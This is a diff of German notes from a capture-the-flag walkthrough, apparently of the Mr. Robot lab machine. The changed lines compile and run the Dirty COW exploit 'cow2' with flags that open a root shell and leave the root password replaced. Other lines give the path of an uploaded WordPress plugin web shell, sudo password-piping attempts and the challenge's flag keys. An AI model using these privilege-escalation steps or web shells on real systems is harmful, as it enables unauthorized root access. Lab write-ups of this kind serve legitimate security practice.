@@ -343,14 +343,9 @@ ytt sehll bekommen
 in /home/robot/key-2-of-3.txt
 >der 2te key jetzt mit zugriff\
 >key: 822c73956184f694993bede3eb39f959
+ 
 
-echo -e "abcdefghijklmnopqrstuvwxyz" | sudo -S -u robot -n dc   
 
-echo abcdefghijklmnopqrstuvwxyz | sudo -S -u robot -n dc
-
-echo abcdefghijklmnopqrstuvwxyz | sudo -S dc robot
-
-/opt/bitnami/apps/wordpress/htdocs/wp-content/plugins/shell/test.php
 
 https://github.com/dirtycow/dirtycow.github.io/wiki/PoCs#table-of-pocs
 
@@ -623,14 +618,24 @@ int main(int argc, char** argv){
 ' > cow2.c
 ```
 
-g++ -Wall -pedantic -O2 -std=c++11 -pthread -o cow2 cow2.c -lutil
+Kompilieren mit diesem Befehl:
 
-./cow2 -s
+`g++ -Wall -pedantic -O2 -std=c++11 -pthread -o cow2 cow2.c -lutil`
+
+starten mit:
+> -s Öffnet direkt die shell nach erfolg \
+> -n sorgt dafür das die ursprüngliches ROOT passwort nicht wieder her gestellt wird 
+
+`./cow2 -s -n`
 
 root pw nun >dirtyCowFun<
 
+dirtyCowFun\n
+
 # im Root
 
-> im Root verzeichnis liegt der dritte Key
+> Direkt im Root verzeichnis (`/root/key-3-of-3.txt`) liegt der dritte Key
 `04787ddef27c3dee1ee161b21670b4e4`
 
+Verzeichnis des Hochgeladenen Skriptes
+`/opt/bitnami/apps/wordpress/htdocs/wp-content/plugins/shell/test.php`
